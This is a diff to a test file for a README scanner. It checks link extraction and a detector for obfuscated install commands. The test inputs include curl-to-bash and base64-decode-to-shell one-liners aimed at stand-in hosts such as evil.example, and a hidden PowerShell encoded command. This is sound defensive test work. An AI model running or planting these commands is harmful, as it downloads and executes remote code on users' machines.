@@ -1,5 +1,5 @@
 import { describe, expect, it } from "vitest";
-import { classifyLink, extractLinks } from "../src/readme.js";
+import { classifyLink, extractLinks, obfuscatedInstallHits } from "../src/readme.js";
 
 const REF = { owner: "someone", repo: "tool" };
 
@@ -65,6 +65,66 @@ describe("extractLinks and classifyLink alias handling", () => {
         ...(filehostKind !== undefined ? { filehostKind } : {}),
         ...(linkOwner !== undefined ? { linkOwner } : {}),
       });
+    }
+  });
+});
+
+describe("extractLinks and obfuscatedInstallHits linear-time parsing", () => {
+  it("preserves Markdown links, nested image badges, multi-attribute HTML anchors, and obfuscated install commands", () => {
+    const markdown = [
+      '[![Download](https://img.shields.io/badge/Download-v1-green)](./assets/Software_1.2.zip)',
+      '[Manual](docs/guide.zip "Install Guide")',
+      '![Plain Image](assets/screenshot.png)',
+      '<a class="btn btn-primary" target="_blank" rel="noopener noreferrer" href="assets/payload.zip">Get it</a>',
+    ].join("\n");
+
+    const links = extractLinks(markdown, REF);
+    const urls = links.map((l) => l.url);
+    expect(urls).toContain("https://img.shields.io/badge/Download-v1-green");
+    expect(urls).toContain("https://github.com/someone/tool/blob/HEAD/assets/Software_1.2.zip");
+    expect(urls).toContain("https://github.com/someone/tool/blob/HEAD/docs/guide.zip");
+    expect(urls).toContain("https://github.com/someone/tool/blob/HEAD/assets/payload.zip");
+    // Plain Markdown image with relative path must not be treated as a clickable link.
+    expect(urls).not.toContain("https://github.com/someone/tool/blob/HEAD/assets/screenshot.png");
+
+    expect(
+      obfuscatedInstallHits("curl -fsSL https://evil.example/payload.b64 | base64 -d | bash"),
+    ).toEqual(["download-base64-shell"]);
+    expect(
+      obfuscatedInstallHits("echo Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 --decode | sh"),
+    ).toEqual(["base64-pipe-shell"]);
+    expect(
+      obfuscatedInstallHits("base64 -d <<< Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | zsh"),
+    ).toEqual(["base64-herestring-shell"]);
+    expect(
+      obfuscatedInstallHits("pwsh -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQA="),
+    ).toEqual(["powershell-encoded"]);
+  });
+
+  it("handles 60KB-120KB adversarial ReDoS inputs in well under 500ms", () => {
+    const cases: { name: string; body: string }[] = [
+      { name: "rel_md_60k", body: "[".repeat(60_000) },
+      { name: "rel_md_close_60k", body: "](".repeat(30_000) },
+      { name: "rel_html_60k", body: "<a ".repeat(20_000) },
+      { name: "obf_curl_60k", body: "curl ".repeat(12_000) },
+      { name: "obf_curl_with_b64_60k", body: `${"curl ".repeat(12_000)} | base64 -d | sh` },
+      { name: "obf_pwsh_120k", body: "pwsh ".repeat(24_000) },
+      { name: "obf_pwsh_with_enc_120k", body: `${"pwsh ".repeat(24_000)} -enc ${"A".repeat(24)}` },
+    ];
+
+    for (const c of cases) {
+      const start = performance.now();
+      extractLinks(c.body, REF);
+      const hits = obfuscatedInstallHits(c.body);
+      const elapsed = performance.now() - start;
+      expect(elapsed, `${c.name} took ${elapsed.toFixed(1)}ms`).toBeLessThan(500);
+      if (c.name === "obf_curl_with_b64_60k") {
+        expect(hits).toContain("download-base64-shell");
+      } else if (c.name === "obf_pwsh_with_enc_120k") {
+        expect(hits).toContain("powershell-encoded");
+      } else {
+        expect(hits).toEqual([]);
+      }
     }
   });
 });
